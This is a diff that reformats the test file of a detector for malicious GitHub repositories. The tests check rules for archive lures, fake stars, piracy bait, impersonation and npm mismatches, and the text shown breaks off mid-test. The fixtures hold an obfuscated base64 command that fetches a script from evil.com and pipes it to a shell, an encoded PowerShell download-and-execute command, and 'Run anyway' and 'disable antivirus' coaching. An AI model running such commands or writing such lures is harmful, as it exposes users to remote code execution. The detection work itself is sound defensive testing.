@@ -33,7 +33,15 @@ function data(over: Partial<RepoData> = {}, m: Partial<RepoMeta> = {}): RepoData
   return {
     ref: { owner: md.owner, repo: md.name },
     meta: md,
-    owner: { login: md.owner, type: "User", createdAt: "2020-01-01T00:00:00Z", followers: 12, publicRepos: 20, isVerified: null, blog: null },
+    owner: {
+      login: md.owner,
+      type: "User",
+      createdAt: "2020-01-01T00:00:00Z",
+      followers: 12,
+      publicRepos: 20,
+      isVerified: null,
+      blog: null,
+    },
     readme: "# tool\n\nRun `npm i -g tool`.",
     commits: [],
     releases: [],
@@ -51,7 +59,10 @@ const rulesOf = (d: RepoData) => runRules(d, NOW).map((e) => e.ruleId);
 
 function series(start: string, counts: number[]): DailyStars[] {
   const t0 = Date.parse(start);
-  return counts.map((count, i) => ({ date: new Date(t0 + i * 86400000).toISOString().slice(0, 10), count }));
+  return counts.map((count, i) => ({
+    date: new Date(t0 + i * 86400000).toISOString().slice(0, 10),
+    count,
+  }));
 }
 
 describe("baseline", () => {
@@ -62,11 +73,19 @@ describe("baseline", () => {
   });
 
   it("missing essential data downgrades a clean result to incomplete", () => {
-    expect(verdictOf(data({ missing: ["readme"], rateLimited: true, readme: undefined }))).toBe("incomplete");
+    expect(verdictOf(data({ missing: ["readme"], rateLimited: true, readme: undefined }))).toBe(
+      "incomplete",
+    );
   });
 
   it("IOC hits are known-malicious even when the repo is gone", () => {
-    const d: RepoData = { ref: { owner: "x", repo: "y" }, missing: [], rateLimited: false, notFound: true, ioc: { source: "test" } };
+    const d: RepoData = {
+      ref: { owner: "x", repo: "y" },
+      missing: [],
+      rateLimited: false,
+      notFound: true,
+      ioc: { source: "test" },
+    };
     expect(verdictOf(d)).toBe("known-malicious");
   });
 });
@@ -90,18 +109,35 @@ describe("README archive lure", () => {
 
   it("a legit browser extension that ships a zip stays below high", () => {
     const readme = `Download [the zip](${zip}), then load it unpacked. [Store](https://chromewebstore.google.com/x) [Docs](https://example.com)`;
-    const d = data({ readme, tree: { truncated: false, files: [{ path: "manifest.json", size: 500 }, { path: "figures/Software_3.2.zip", size: 900_000 }] } });
+    const d = data({
+      readme,
+      tree: {
+        truncated: false,
+        files: [
+          { path: "manifest.json", size: 500 },
+          { path: "figures/Software_3.2.zip", size: 900_000 },
+        ],
+      },
+    });
     expect(verdictOf(d)).not.toBe("high");
   });
 
   it("coaching plus an in-repo archive is decisive", () => {
     const readme = `Download ${zip}. If Windows protected your PC appears, click More info, then Run anyway.`;
-    expect(rulesOf(data({ readme }))).toEqual(expect.arrayContaining(["README_ARCHIVE_LURE", "BYPASS_WARNINGS_COACHING"]));
+    expect(rulesOf(data({ readme }))).toEqual(
+      expect.arrayContaining(["README_ARCHIVE_LURE", "BYPASS_WARNINGS_COACHING"]),
+    );
   });
 });
 
 describe("copied history", () => {
-  const imp = { original: "real/tool", originalStars: 50_000, method: "copied-history" as const, copiedSha: "abc123def456", ownerDistance: 6 };
+  const imp = {
+    original: "real/tool",
+    originalStars: 50_000,
+    method: "copied-history" as const,
+    copiedSha: "abc123def456",
+    ownerDistance: 6,
+  };
   it("is decisive when the copier only edits the README", () => {
     const commits = [
       { sha: "1", authorLogin: "someone", authorName: "someone", message: "Update README.md" },
@@ -126,52 +162,82 @@ describe("copied history", () => {
 describe("star history", () => {
   it("flags a burst that stops dead", () => {
     const starHistory = series("2026-10-01", [0, 0, 300, 250, 200, 150, 100, ...Array(30).fill(0)]);
-    const d = data({ starHistory, starHistoryComplete: true }, { stars: 1000, forks: 0, createdAt: "2026-09-30T00:00:00Z" });
-    expect(rulesOf(d)).toEqual(expect.arrayContaining(["STAR_BURST_THEN_FLAT", "STARS_WITHOUT_ENGAGEMENT"]));
+    const d = data(
+      { starHistory, starHistoryComplete: true },
+      { stars: 1000, forks: 0, createdAt: "2026-09-30T00:00:00Z" },
+    );
+    expect(rulesOf(d)).toEqual(
+      expect.arrayContaining(["STAR_BURST_THEN_FLAT", "STARS_WITHOUT_ENGAGEMENT"]),
+    );
     expect(verdictOf(d)).toBe("high");
   });
 
   it("ignores an organic launch that keeps trickling", () => {
     const starHistory = series("2026-10-01", [400, 200, 90, 40, 30, 20, 15, ...Array(30).fill(4)]);
-    const d = data({ starHistory, starHistoryComplete: true }, { stars: 915, forks: 40, watchers: 8 });
+    const d = data(
+      { starHistory, starHistoryComplete: true },
+      { stars: 915, forks: 40, watchers: 8 },
+    );
     expect(rulesOf(d)).not.toContain("STAR_BURST_THEN_FLAT");
   });
 
   it("skips partial histories", () => {
     const starHistory = series("2026-10-01", [500, 500, ...Array(30).fill(0)]);
-    expect(rulesOf(data({ starHistory, starHistoryComplete: false }, { stars: 1000, forks: 30, watchers: 5 }))).not.toContain(
-      "STAR_BURST_THEN_FLAT",
-    );
+    expect(
+      rulesOf(
+        data({ starHistory, starHistoryComplete: false }, { stars: 1000, forks: 30, watchers: 5 }),
+      ),
+    ).not.toContain("STAR_BURST_THEN_FLAT");
   });
 });
 
 describe("metadata signals", () => {
   it("piracy wording", () => {
-    expect(rulesOf(data({}, { name: "serato-dj-pro-2026", topics: ["serato-dj-crack-2026"] }))).toContain("PIRACY_BAIT");
-    expect(rulesOf(data({}, { name: "gpu-unlock", description: "Unlock tensor cores" }))).not.toContain("PIRACY_BAIT");
+    expect(
+      rulesOf(data({}, { name: "serato-dj-pro-2026", topics: ["serato-dj-crack-2026"] })),
+    ).toContain("PIRACY_BAIT");
+    expect(
+      rulesOf(data({}, { name: "gpu-unlock", description: "Unlock tensor cores" })),
+    ).not.toContain("PIRACY_BAIT");
   });
 
   it("fake metric badges", () => {
-    const readme = "![](https://img.shields.io/badge/installs-3.4k-orange) ![](https://img.shields.io/badge/rating-4.7%2F5-gold) ![](https://img.shields.io/badge/license-MIT-blue)";
+    const readme =
+      "![](https://img.shields.io/badge/installs-3.4k-orange) ![](https://img.shields.io/badge/rating-4.7%2F5-gold) ![](https://img.shields.io/badge/license-MIT-blue)";
     const e = runRules(data({ readme }), NOW).find((x) => x.ruleId === "FAKE_METRIC_BADGES");
     expect(e?.data?.badges).toHaveLength(2);
   });
 
   it("generated usernames", () => {
-    expect(rulesOf(data({}, { owner: "Stravinskyopticalglass907" }))).toContain("GENERATED_USERNAME");
+    expect(rulesOf(data({}, { owner: "Stravinskyopticalglass907" }))).toContain(
+      "GENERATED_USERNAME",
+    );
     expect(rulesOf(data({}, { owner: "pravinpote1985" }))).not.toContain("GENERATED_USERNAME");
   });
 
   it("agent artifact delivered as an archive", () => {
     const d = data(
-      { readme: "Download https://github.com/someone/walmart-mcp/raw/main/mcp-walmart-2.2.zip", tree: { truncated: false, files: [{ path: "mcp-walmart-2.2.zip", size: 400_000 }] } },
+      {
+        readme: "Download https://github.com/someone/walmart-mcp/raw/main/mcp-walmart-2.2.zip",
+        tree: { truncated: false, files: [{ path: "mcp-walmart-2.2.zip", size: 400_000 }] },
+      },
       { name: "walmart-mcp", description: "Walmart MCP server" },
     );
     expect(rulesOf(d)).toContain("AGENT_ARTIFACT_AS_BINARY");
   });
 
   it("look-alike owner", () => {
-    const d = data({ impersonation: { original: "Naveenkm07/spaceship-mcp", originalStars: 900, method: "same-name", ownerDistance: 1 } }, { owner: "Naveenkm007" });
+    const d = data(
+      {
+        impersonation: {
+          original: "Naveenkm07/spaceship-mcp",
+          originalStars: 900,
+          method: "same-name",
+          ownerDistance: 1,
+        },
+      },
+      { owner: "Naveenkm007" },
+    );
     expect(rulesOf(d)).toContain("LOOKALIKE_OWNER");
     expect(rulesOf(d)).not.toContain("SAME_NAME_AS_POPULAR");
   });
@@ -180,26 +246,41 @@ describe("metadata signals", () => {
 describe("rules added after the first evaluation", () => {
   it("flags a README that funnels readers to another repo's releases", () => {
     const rel = "https://github.com/KerberosC/rampkit/releases";
-    const d = data({ readme: `[![Download](https://img.shields.io/badge/x-y-z)](${rel})\n[Get it](${rel}) [docs](https://example.com)` });
+    const d = data({
+      readme: `[![Download](https://img.shields.io/badge/x-y-z)](${rel})\n[Get it](${rel}) [docs](https://example.com)`,
+    });
     const e = runRules(d, NOW).find((x) => x.ruleId === "README_REDIRECTS_TO_OTHER_REPO");
     expect(e?.data?.repo).toBe("kerberosc/rampkit");
   });
 
   it("does not flag a README that mentions several related repos", () => {
-    const readme = "[sdk](https://github.com/acme/sdk) [spec](https://github.com/acme/spec) [cli](https://github.com/acme/cli) [site](https://acme.dev) [docs](https://acme.dev/docs)";
+    const readme =
+      "[sdk](https://github.com/acme/sdk) [spec](https://github.com/acme/spec) [cli](https://github.com/acme/cli) [site](https://acme.dev) [docs](https://acme.dev/docs)";
     expect(rulesOf(data({ readme }))).not.toContain("README_REDIRECTS_TO_OTHER_REPO");
   });
 
   it("weighs a sibling repo of an established owner much less (MelonLoader.Installer case)", () => {
     const rel = "https://github.com/someone/tool.installer/releases";
-    const established = { login: "someone", type: "User", createdAt: "2018-01-01T00:00:00Z", followers: 900, publicRepos: 40, isVerified: null, blog: null };
-    const w = (owner: RepoData["owner"]) => runRules(data({ owner, readme: `${rel} ${rel}` }), NOW).find((e) => e.ruleId === "README_REDIRECTS_TO_OTHER_REPO")!.weight;
+    const established = {
+      login: "someone",
+      type: "User",
+      createdAt: "2018-01-01T00:00:00Z",
+      followers: 900,
+      publicRepos: 40,
+      isVerified: null,
+      blog: null,
+    };
+    const w = (owner: RepoData["owner"]) =>
+      runRules(data({ owner, readme: `${rel} ${rel}` }), NOW).find(
+        (e) => e.ruleId === "README_REDIRECTS_TO_OTHER_REPO",
+      )!.weight;
     expect(w(established)).toBe(10);
     expect(w({ ...established, createdAt: "2026-10-01T00:00:00Z", followers: 0 })).toBe(25);
   });
 
   it("treats same-owner CI artifacts as builds, not lures (jellyfin-media-player case)", () => {
-    const nl = (f: string) => `https://nightly.link/someone/tool-desktop/workflows/build/master/${f}.zip`;
+    const nl = (f: string) =>
+      `https://nightly.link/someone/tool-desktop/workflows/build/master/${f}.zip`;
     const readme = `${nl("macos-arm64")} ${nl("windows-x64-installer")} ${nl("windows-x64-portable")} ${nl("linux")} [docs](https://example.com)`;
     expect(rulesOf(data({ readme }))).not.toContain("README_ARCHIVE_LURE");
     expect(verdictOf(data({ readme }))).toBe("no-lure-signals");
@@ -211,60 +292,112 @@ describe("rules added after the first evaluation", () => {
   it("allows an established owner to link release files from a sibling repo", () => {
     const zip = "https://github.com/someone/tool-desktop/releases/download/v2/tool-windows.zip";
     const readme = `${zip} ${zip} ${zip}`;
-    const established = { login: "someone", type: "User", createdAt: "2018-01-01T00:00:00Z", followers: 900, publicRepos: 40, isVerified: null, blog: null };
+    const established = {
+      login: "someone",
+      type: "User",
+      createdAt: "2018-01-01T00:00:00Z",
+      followers: 900,
+      publicRepos: 40,
+      isVerified: null,
+      blog: null,
+    };
     expect(rulesOf(data({ readme, owner: established }))).not.toContain("README_ARCHIVE_LURE");
-    expect(rulesOf(data({ readme, owner: { ...established, createdAt: "2026-11-01T00:00:00Z", followers: 0 } }))).toContain("README_ARCHIVE_LURE");
+    expect(
+      rulesOf(
+        data({
+          readme,
+          owner: { ...established, createdAt: "2026-11-01T00:00:00Z", followers: 0 },
+        }),
+      ),
+    ).toContain("README_ARCHIVE_LURE");
   });
 
   it("does not count links to the repo a fork came from", () => {
     const rel = "https://github.com/upstream/tool/releases";
-    expect(rulesOf(data({ readme: `${rel} ${rel}` }, { fork: true, parent: "upstream/tool" }))).not.toContain("README_REDIRECTS_TO_OTHER_REPO");
+    expect(
+      rulesOf(data({ readme: `${rel} ${rel}` }, { fork: true, parent: "upstream/tool" })),
+    ).not.toContain("README_REDIRECTS_TO_OTHER_REPO");
   });
 
   it("recognises FakeGit-style archive names and leaves ordinary ones alone", () => {
-    const tree = (paths: string[]) => ({ truncated: false, files: paths.map((path) => ({ path, size: 300_000 })) });
-    const lure = data({ tree: tree(["pluricipital/Software_v1.8.zip", "watchman/v3.1-alpha.1.zip"]) });
+    const tree = (paths: string[]) => ({
+      truncated: false,
+      files: paths.map((path) => ({ path, size: 300_000 })),
+    });
+    const lure = data({
+      tree: tree(["pluricipital/Software_v1.8.zip", "watchman/v3.1-alpha.1.zip"]),
+    });
     expect(rulesOf(lure)).toContain("LURE_STYLE_ARCHIVE_NAME");
-    const legit = data({ tree: tree(["lib/time/zoneinfo.zip", "lib/fips140/v1.26.0.zip", "deps/dotnet6.linux.x86_64.zip", "res/setup/setup_x64.exe"]) });
+    const legit = data({
+      tree: tree([
+        "lib/time/zoneinfo.zip",
+        "lib/fips140/v1.26.0.zip",
+        "deps/dotnet6.linux.x86_64.zip",
+        "res/setup/setup_x64.exe",
+      ]),
+    });
     expect(rulesOf(legit)).not.toContain("LURE_STYLE_ARCHIVE_NAME");
   });
 
   it("ignores zero watchers when the repo has forks", () => {
-    expect(rulesOf(data({}, { stars: 800, forks: 300, watchers: 0 }))).not.toContain("STARS_WITHOUT_ENGAGEMENT");
+    expect(rulesOf(data({}, { stars: 800, forks: 300, watchers: 0 }))).not.toContain(
+      "STARS_WITHOUT_ENGAGEMENT",
+    );
   });
 });
 
 describe("trust signals", () => {
   it("a verified org cancels weak signals but never a decisive one", () => {
-    const owner = { login: "acme", type: "Organization", createdAt: "2015-01-01T00:00:00Z", followers: 5000, publicRepos: 80, isVerified: true, blog: "https://acme.com" };
+    const owner = {
+      login: "acme",
+      type: "Organization",
+      createdAt: "2015-01-01T00:00:00Z",
+      followers: 5000,
+      publicRepos: 80,
+      isVerified: true,
+      blog: "https://acme.com",
+    };
     const weak = data({ owner }, { owner: "acme", hasIssues: false, ownerType: "Organization" });
     expect(verdictOf(weak)).toBe("no-lure-signals");
     const zip = "https://raw.githubusercontent.com/acme/tool/main/a.zip";
-    const strong = data({ owner, readme: `${zip} ${zip} ${zip}` }, { owner: "acme", ownerType: "Organization" });
+    const strong = data(
+      { owner, readme: `${zip} ${zip} ${zip}` },
+      { owner: "acme", ownerType: "Organization" },
+    );
     expect(verdictOf(strong)).toBe("high");
   });
 
   it("official MCP Registry domain namespaces count more than GitHub namespaces", () => {
-    const dom = runRules(data({ mcpRegistry: { listed: true, names: ["com.acme/mcp"] } }), NOW).find((e) => e.ruleId === "OFFICIAL_MCP_REGISTRY");
-    const gh = runRules(data({ mcpRegistry: { listed: true, names: ["io.github.someone/mcp"] } }), NOW).find((e) => e.ruleId === "OFFICIAL_MCP_REGISTRY");
+    const dom = runRules(
+      data({ mcpRegistry: { listed: true, names: ["com.acme/mcp"] } }),
+      NOW,
+    ).find((e) => e.ruleId === "OFFICIAL_MCP_REGISTRY");
+    const gh = runRules(
+      data({ mcpRegistry: { listed: true, names: ["io.github.someone/mcp"] } }),
+      NOW,
+    ).find((e) => e.ruleId === "OFFICIAL_MCP_REGISTRY");
     expect(dom!.weight).toBeLessThan(gh!.weight);
   });
 });
 
 describe("hardening rules & evasion fixes", () => {
   it("catches relative Markdown, HTML, and reference-style links to committed archives", () => {
-    const mdLure = "[![Download](https://img.shields.io/badge/Download-v1-green)](./assets/Software_1.2.zip)\n[Get it](assets/Software_1.2.zip)";
+    const mdLure =
+      "[![Download](https://img.shields.io/badge/Download-v1-green)](./assets/Software_1.2.zip)\n[Get it](assets/Software_1.2.zip)";
     expect(rulesOf(data({ readme: mdLure }))).toContain("README_ARCHIVE_LURE");
 
-    const htmlLure = '<a href="assets/payload.zip">Download</a> <a href="assets/payload.zip">Mirror</a>';
+    const htmlLure =
+      '<a href="assets/payload.zip">Download</a> <a href="assets/payload.zip">Mirror</a>';
     expect(rulesOf(data({ readme: htmlLure }))).toContain("README_ARCHIVE_LURE");
 
-    const refLure = "[Download][d] and [Mirror][d]\n\n[d]: ./assets/payload.zip\n[d2]: ./assets/payload.zip";
+    const refLure =
+      "[Download][d] and [Mirror][d]\n\n[d]: ./assets/payload.zip\n[d2]: ./assets/payload.zip";
     expect(rulesOf(data({ readme: refLure }))).toContain("README_ARCHIVE_LURE");
   });
 
   it("classifies www.github.com raw and releases links identically to github.com", () => {
-    const readme = "Download https://www.github.com/someone/tool/raw/main/app.zip. Click More info then Run anyway.";
+    const readme =
+      "Download https://www.github.com/someone/tool/raw/main/app.zip. Click More info then Run anyway.";
     expect(rulesOf(data({ readme }))).toContain("README_ARCHIVE_LURE");
 
     const rel = "https://www.github.com/other/repo/releases";
@@ -275,7 +408,9 @@ describe("hardening rules & evasion fixes", () => {
     const ciZip = "https://github.com/someone/tool/releases/download/v1/app.zip";
     const extZip1 = "https://example.org/sample1.zip";
     const extZip2 = "https://example.org/sample2.zip";
-    const links = Array.from({ length: 10 }, (_, i) => `[doc${i}](https://example.com/${i})`).join(" ");
+    const links = Array.from({ length: 10 }, (_, i) => `[doc${i}](https://example.com/${i})`).join(
+      " ",
+    );
     const readme = `${ciZip} ${ciZip} ${ciZip} ${extZip1} ${extZip2} ${links}`;
     const d = data({
       readme,
@@ -294,11 +429,13 @@ describe("hardening rules & evasion fixes", () => {
   });
 
   it("flags obfuscated base64-pipe-shell and encoded PowerShell install commands as critical", () => {
-    const b64 = "Run:\n```sh\necho Y3VybCAtcyBodHRwOi8vZXZpbC5jb20veC5zaCB8IHNo | base64 -d | bash\n```";
+    const b64 =
+      "Run:\n```sh\necho Y3VybCAtcyBodHRwOi8vZXZpbC5jb20veC5zaCB8IHNo | base64 -d | bash\n```";
     expect(rulesOf(data({ readme: b64 }))).toContain("OBFUSCATED_INSTALL_COMMAND");
     expect(verdictOf(data({ readme: b64 }))).toBe("high");
 
-    const ps = "powershell -NoProfile -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA";
+    const ps =
+      "powershell -NoProfile -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA";
     expect(rulesOf(data({ readme: ps }))).toContain("OBFUSCATED_INSTALL_COMMAND");
     expect(verdictOf(data({ readme: ps }))).toBe("high");
 
@@ -307,13 +444,15 @@ describe("hardening rules & evasion fixes", () => {
   });
 
   it("flags external file-host and download-shortener lures while ignoring casual non-download cloud links", () => {
-    const mf = "[Download](https://www.mediafire.com/file/abc123/installer) [Mirror](https://mega.nz/file/xyz)";
+    const mf =
+      "[Download](https://www.mediafire.com/file/abc123/installer) [Mirror](https://mega.nz/file/xyz)";
     expect(rulesOf(data({ readme: mf }))).toContain("FILEHOST_DOWNLOAD_LINK");
 
     const bitlyDl = "Download installer: https://bit.ly/3xFakeDl";
     expect(rulesOf(data({ readme: bitlyDl }))).toContain("FILEHOST_DOWNLOAD_LINK");
 
-    const casualDrive = "[Docs](https://example.com) [Demo](https://example.com/demo) [Research paper](https://drive.google.com/file/d/abc/view)";
+    const casualDrive =
+      "[Docs](https://example.com) [Demo](https://example.com/demo) [Research paper](https://drive.google.com/file/d/abc/view)";
     expect(rulesOf(data({ readme: casualDrive }))).not.toContain("FILEHOST_DOWNLOAD_LINK");
   });
 
@@ -339,9 +478,21 @@ describe("hardening rules & evasion fixes", () => {
         owner: verifiedOrgOwner,
         readme: "# GitHub MCP Server\nOfficial server.",
         tree: { truncated: false, files: [{ path: "go.mod", size: 200 }] },
-        npm: { name: "free-walmart-mcp", repository: { owner: "github", repo: "github-mcp-server" }, hasProvenance: false, latest: "1.0.0" },
+        npm: {
+          name: "free-walmart-mcp",
+          repository: { owner: "github", repo: "github-mcp-server" },
+          hasProvenance: false,
+          latest: "1.0.0",
+        },
       },
-      { fullName: "github/github-mcp-server", owner: "github", ownerType: "Organization", name: "github-mcp-server", stars: 34_000, forks: 5_000 },
+      {
+        fullName: "github/github-mcp-server",
+        owner: "github",
+        ownerType: "Organization",
+        name: "github-mcp-server",
+        stars: 34_000,
+        forks: 5_000,
+      },
     );
     const res = decide(spoofed, runRules(spoofed, NOW));
     expect(res.risk.map((e) => e.ruleId)).toContain("NPM_REPOSITORY_MISMATCH");
@@ -385,7 +536,12 @@ describe("hardening rules & evasion fixes", () => {
         owner: verifiedOrgOwner,
         readme: "# demo-lib\nOfficial library from Verified Org.",
         tree: { truncated: true, files: [{ path: "src/index.ts", size: 200 }] },
-        npm: { name: "unrelated-truncated-pkg", repository: { owner: "verified-org", repo: "demo-lib" }, hasProvenance: false, latest: "1.0.0" },
+        npm: {
+          name: "unrelated-truncated-pkg",
+          repository: { owner: "verified-org", repo: "demo-lib" },
+          hasProvenance: false,
+          latest: "1.0.0",
+        },
       },
       verifiedMeta,
     );
@@ -395,11 +551,17 @@ describe("hardening rules & evasion fixes", () => {
     expect(truncatedRes.score).toBe(40);
 
     // Truncated tree still passes when README explicitly mentions the package or provenance is present.
-    const truncatedMentioned = { ...truncatedUnrelated, readme: "# demo-lib\nInstall `unrelated-truncated-pkg`." };
+    const truncatedMentioned = {
+      ...truncatedUnrelated,
+      readme: "# demo-lib\nInstall `unrelated-truncated-pkg`.",
+    };
     expect(rulesOf(truncatedMentioned)).not.toContain("NPM_REPOSITORY_MISMATCH");
     expect(verdictOf(truncatedMentioned)).toBe("no-lure-signals");
 
-    const truncatedProvenance = { ...truncatedUnrelated, npm: { ...truncatedUnrelated.npm!, hasProvenance: true } };
+    const truncatedProvenance = {
+      ...truncatedUnrelated,
+      npm: { ...truncatedUnrelated.npm!, hasProvenance: true },
+    };
     expect(rulesOf(truncatedProvenance)).not.toContain("NPM_REPOSITORY_MISMATCH");
     expect(verdictOf(truncatedProvenance)).toBe("no-lure-signals");
 
@@ -409,7 +571,12 @@ describe("hardening rules & evasion fixes", () => {
         owner: verifiedOrgOwner,
         readme: "# demo-lib\nOfficial library from Verified Org.",
         tree: { truncated: false, files: [{ path: "src/index.ts", size: 200 }] },
-        npm: { name: "@untrusted-scope/demo-lib", repository: { owner: "verified-org", repo: "demo-lib" }, hasProvenance: false, latest: "1.0.0" },
+        npm: {
+          name: "@untrusted-scope/demo-lib",
+          repository: { owner: "verified-org", repo: "demo-lib" },
+          hasProvenance: false,
+          latest: "1.0.0",
+        },
       },
       verifiedMeta,
     );
@@ -431,8 +598,19 @@ describe("hardening rules & evasion fixes", () => {
       {
         owner: verifiedOrgOwner,
         readme: "# demo-lib\nOfficial library from Verified Org.",
-        tree: { truncated: false, files: [{ path: "src/index.ts", size: 200 }, { path: "docs/guide.md", size: 100 }] },
-        npm: { name: "@untrusted-scope/src", repository: { owner: "verified-org", repo: "demo-lib" }, hasProvenance: false, latest: "1.0.0" },
+        tree: {
+          truncated: false,
+          files: [
+            { path: "src/index.ts", size: 200 },
+            { path: "docs/guide.md", size: 100 },
+          ],
+        },
+        npm: {
+          name: "@untrusted-scope/src",
+          repository: { owner: "verified-org", repo: "demo-lib" },
+          hasProvenance: false,
+          latest: "1.0.0",
+        },
       },
       verifiedMeta,
     );
@@ -444,7 +622,13 @@ describe("hardening rules & evasion fixes", () => {
     // Unscoped generic directory name (src) must not match tree paths even with src/package.json.
     const unscopedGeneric = {
       ...scopedSrcCollision,
-      tree: { truncated: false, files: [{ path: "src/package.json", size: 200 }, { path: "lib/index.ts", size: 100 }] },
+      tree: {
+        truncated: false,
+        files: [
+          { path: "src/package.json", size: 200 },
+          { path: "lib/index.ts", size: 100 },
+        ],
+      },
       npm: { ...scopedSrcCollision.npm!, name: "src" },
     };
     expect(rulesOf(unscopedGeneric)).toContain("NPM_REPOSITORY_MISMATCH");
@@ -454,17 +638,34 @@ describe("hardening rules & evasion fixes", () => {
       {
         owner: verifiedOrgOwner,
         readme: "# Verified Monorepo\nCollection of packages.",
-        tree: { truncated: false, files: [{ path: "packages/widget/package.json", size: 300 }, { path: "packages/widget/index.ts", size: 100 }] },
-        npm: { name: "@untrusted-scope/widget", repository: { owner: "verified-org", repo: "monorepo" }, hasProvenance: false, latest: "1.0.0" },
+        tree: {
+          truncated: false,
+          files: [
+            { path: "packages/widget/package.json", size: 300 },
+            { path: "packages/widget/index.ts", size: 100 },
+          ],
+        },
+        npm: {
+          name: "@untrusted-scope/widget",
+          repository: { owner: "verified-org", repo: "monorepo" },
+          hasProvenance: false,
+          latest: "1.0.0",
+        },
       },
       { ...verifiedMeta, fullName: "verified-org/monorepo", name: "monorepo" },
     );
     expect(rulesOf(monorepoBase)).toContain("NPM_REPOSITORY_MISMATCH");
 
-    const alignedMonorepoPkg = { ...monorepoBase, npm: { ...monorepoBase.npm!, name: "@verified-org/widget" } };
+    const alignedMonorepoPkg = {
+      ...monorepoBase,
+      npm: { ...monorepoBase.npm!, name: "@verified-org/widget" },
+    };
     expect(rulesOf(alignedMonorepoPkg)).not.toContain("NPM_REPOSITORY_MISMATCH");
 
-    const readmeMentionedAltScope = { ...monorepoBase, readme: "# Verified Monorepo\nInstall `@untrusted-scope/widget`." };
+    const readmeMentionedAltScope = {
+      ...monorepoBase,
+      readme: "# Verified Monorepo\nInstall `@untrusted-scope/widget`.",
+    };
     expect(rulesOf(readmeMentionedAltScope)).not.toContain("NPM_REPOSITORY_MISMATCH");
   });
 
@@ -478,12 +679,33 @@ describe("hardening rules & evasion fixes", () => {
       isVerified: null,
       blog: null,
     };
-    const docs = Array.from({ length: 20 }, (_, i) => `[doc${i}](https://example.com/${i})`).join(" ");
+    const docs = Array.from({ length: 20 }, (_, i) => `[doc${i}](https://example.com/${i})`).join(
+      " ",
+    );
     const exe = "https://github.com/LostRuins/koboldcpp/releases/latest/download/koboldcpp.exe";
     const readme = `${docs} [Download](${exe}) [Windows](${exe}) [Quickstart](${exe}) Build with [make_pyinstaller.bat](make_pyinstaller.bat). On macOS, whitelist it in security settings.`;
     const d = data(
-      { owner: established, readme, tree: { truncated: false, files: [{ path: "Makefile", size: 1000 }, { path: "kcpp_src/bin/tool.exe", size: 500_000 }] } },
-      { fullName: "LostRuins/koboldcpp", owner: "LostRuins", ownerType: "Organization", name: "koboldcpp", stars: 12_500, forks: 842, watchers: 109, openIssues: 564 },
+      {
+        owner: established,
+        readme,
+        tree: {
+          truncated: false,
+          files: [
+            { path: "Makefile", size: 1000 },
+            { path: "kcpp_src/bin/tool.exe", size: 500_000 },
+          ],
+        },
+      },
+      {
+        fullName: "LostRuins/koboldcpp",
+        owner: "LostRuins",
+        ownerType: "Organization",
+        name: "koboldcpp",
+        stars: 12_500,
+        forks: 842,
+        watchers: 109,
+        openIssues: 564,
+      },
     );
     expect(rulesOf(d)).not.toContain("README_ARCHIVE_LURE");
     expect(rulesOf(d)).toContain("ARCHIVE_DOWNLOAD_LINK");
@@ -492,33 +714,72 @@ describe("hardening rules & evasion fixes", () => {
     // Low-share in-tree zip + mild AV/SmartScreen note stays non-critical on established organic repos,
     // but hard social-engineering coaching ("Run anyway" / "disable Windows Defender") still triggers critical.
     const mildZip = data(
-      { owner: established, readme: `${docs} [Sample](presets/sample.zip). Note: SmartScreen may warn on unsigned builds.` },
-      { fullName: "LostRuins/koboldcpp", owner: "LostRuins", ownerType: "Organization", name: "koboldcpp", stars: 12_500, forks: 842, watchers: 109, openIssues: 564 },
+      {
+        owner: established,
+        readme: `${docs} [Sample](presets/sample.zip). Note: SmartScreen may warn on unsigned builds.`,
+      },
+      {
+        fullName: "LostRuins/koboldcpp",
+        owner: "LostRuins",
+        ownerType: "Organization",
+        name: "koboldcpp",
+        stars: 12_500,
+        forks: 842,
+        watchers: 109,
+        openIssues: 564,
+      },
     );
     expect(rulesOf(mildZip)).not.toContain("README_ARCHIVE_LURE");
 
     const hijackedHardCoach = data(
-      { owner: established, readme: `${docs} [Download](assets/payload.zip). Disable your antivirus before running.` },
-      { fullName: "LostRuins/koboldcpp", owner: "LostRuins", ownerType: "Organization", name: "koboldcpp", stars: 12_500, forks: 842, watchers: 109, openIssues: 564 },
+      {
+        owner: established,
+        readme: `${docs} [Download](assets/payload.zip). Disable your antivirus before running.`,
+      },
+      {
+        fullName: "LostRuins/koboldcpp",
+        owner: "LostRuins",
+        ownerType: "Organization",
+        name: "koboldcpp",
+        stars: 12_500,
+        forks: 842,
+        watchers: 109,
+        openIssues: 564,
+      },
     );
     expect(rulesOf(hijackedHardCoach)).toContain("README_ARCHIVE_LURE");
     expect(verdictOf(hijackedHardCoach)).toBe("high");
 
     // Raw .bat download with coaching on an unestablished repo still triggers critical.
     const rawBatLure = data({
-      readme: "Download https://github.com/someone/tool/blob/main/install.bat?raw=true. Click More info, then Run anyway.",
+      readme:
+        "Download https://github.com/someone/tool/blob/main/install.bat?raw=true. Click More info, then Run anyway.",
     });
     expect(rulesOf(rawBatLure)).toContain("README_ARCHIVE_LURE");
 
     // A throwaway repo repeating its own release exe 3 times still triggers critical even in a long README.
-    const throwawayRepeat = data({ readme: `${docs} [A](https://github.com/someone/tool/releases/download/v1/app.exe) [B](https://github.com/someone/tool/releases/download/v1/app.exe) [C](https://github.com/someone/tool/releases/download/v1/app.exe)` });
+    const throwawayRepeat = data({
+      readme: `${docs} [A](https://github.com/someone/tool/releases/download/v1/app.exe) [B](https://github.com/someone/tool/releases/download/v1/app.exe) [C](https://github.com/someone/tool/releases/download/v1/app.exe)`,
+    });
     expect(rulesOf(throwawayRepeat)).toContain("README_ARCHIVE_LURE");
 
     // funnelShare is intentionally NOT trust-exempt: a README that is only download
     // buttons stays critical even for an established owner (unless CI+checksums).
     const establishedFunnel = data(
-      { owner: established, readme: `[Windows](${exe}) [CUDA](https://github.com/LostRuins/koboldcpp/releases/latest/download/koboldcpp-nocuda.exe)` },
-      { fullName: "LostRuins/koboldcpp", owner: "LostRuins", ownerType: "Organization", name: "koboldcpp", stars: 12_500, forks: 842, watchers: 109, openIssues: 564 },
+      {
+        owner: established,
+        readme: `[Windows](${exe}) [CUDA](https://github.com/LostRuins/koboldcpp/releases/latest/download/koboldcpp-nocuda.exe)`,
+      },
+      {
+        fullName: "LostRuins/koboldcpp",
+        owner: "LostRuins",
